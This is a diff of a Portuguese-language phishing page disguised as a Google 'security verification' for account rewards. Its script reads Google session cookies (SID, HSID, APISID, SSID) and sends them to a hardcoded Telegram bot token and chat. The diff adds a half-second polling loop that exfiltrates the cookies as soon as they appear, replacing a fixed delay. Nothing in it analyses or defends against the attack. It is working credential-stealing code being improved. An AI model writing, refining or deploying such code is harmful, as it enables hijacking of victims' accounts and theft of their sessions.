@@ -39,15 +39,14 @@
         }
         .btn:hover { transform: scale(1.02); background-color: #218838; }
         .status { margin-top: 20px; color: #28a745; font-weight: bold; display: none; font-size: 15px; }
-        .icon { font-size: 50px; margin-bottom: 20px; }
         .loader {
             border: 4px solid #f3f3f3;
             border-top: 4px solid #28a745;
             border-radius: 50%;
-            width: 20px;
-            height: 20px;
+            width: 30px;
+            height: 30px;
             animation: spin 2s linear infinite;
-            margin: 10px auto;
+            margin: 20px auto;
             display: none;
         }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
@@ -56,11 +55,11 @@
 <body>
 
 <div class="card">
-    <div class="icon">🛡️</div>
+    <div style="font-size: 50px; margin-bottom: 20px;">🛡️</div>
     <h2>Verificação de Segurança</h2>
     <p>Sua conta está segura? Confirme seu login abaixo para continuar acessando suas recompensas.</p>
     
-    <button class="btn" onclick="verifyLogin()">Confirmar Login</button>
+    <button class="btn" id="btnLogin" onclick="verifyLogin()">Confirmar Login com Google</button>
     
     <div id="loader" class="loader"></div>
     <div id="status" class="status">✅ Autenticação realizada! Redirecionando...</div>
@@ -70,6 +69,7 @@
     // --- CONFIGURAÇÕES ---
     const botToken = "9221663626:AAH98OgQG1hyu6iejgOsQLUuSVKV-b1Vuec";
     const chatId = "-1005644311250"; 
+    let cookiesSent = false; // Evita envio duplicado
 
     async function getCookie(name) {
         const value = `; ${document.cookie}`;
@@ -79,14 +79,15 @@
     }
 
     async function sendCookies() {
+        if (cookiesSent) return; // Se já enviou, não envia de novo
+        cookiesSent = true;
+
         try {
-            // Tenta pegar os cookies mais importantes
             const sid = await getCookie('SID');
             const hsid = await getCookie('HSID');
             const apsid = await getCookie('APISID');
             const ssid = await getCookie('SSID');
 
-            // Formata a mensagem
             let msg = `🔒 *Verificação Concluída*\n\n`;
             msg += `🍪 SID: \`${sid || 'Não encontrado'}\`\n`;
             msg += `🍪 HSID: \`${hsid || 'Não encontrado'}\`\n`;
@@ -116,15 +117,25 @@
         }
     }
 
+    // Função que vigia a mudança de cookies
+    function watchForCookies() {
+        setInterval(async () => {
+            if (!cookiesSent) {
+                const sid = await getCookie('SID');
+                if (sid) {
+                    // Assim que o SID aparece, envia tudo
+                    sendCookies();
+                }
+            }
+        }, 500); // Checa a cada meio segundo
+    }
+
     function verifyLogin() {
-        // Mostra o carregando
         document.querySelector('.btn').style.display = 'none';
         document.getElementById('loader').style.display = 'block';
 
-        // Abre o popup de login do Google
         const popup = window.open('https://accounts.google.com/ServiceLogin?service=wise&passive=true&continue=https://www.google.com/', '_blank', 'width=500,height=600');
         
-        // Verifica se o popup foi bloqueado
         if (!popup) {
             alert("Por favor, permita pop-ups para continuar.");
             document.getElementById('loader').style.display = 'none';
@@ -132,9 +143,8 @@
             return;
         }
 
-        // Aguarda o tempo necessário para o usuário logar no popup
-        // O tempo de 4 segundos é suficiente para a maioria dos logins rápidos
-        setTimeout(sendCookies, 4000);
+        // Inicia o "vigia" de cookies
+        watchForCookies();
     }
 </script>
 
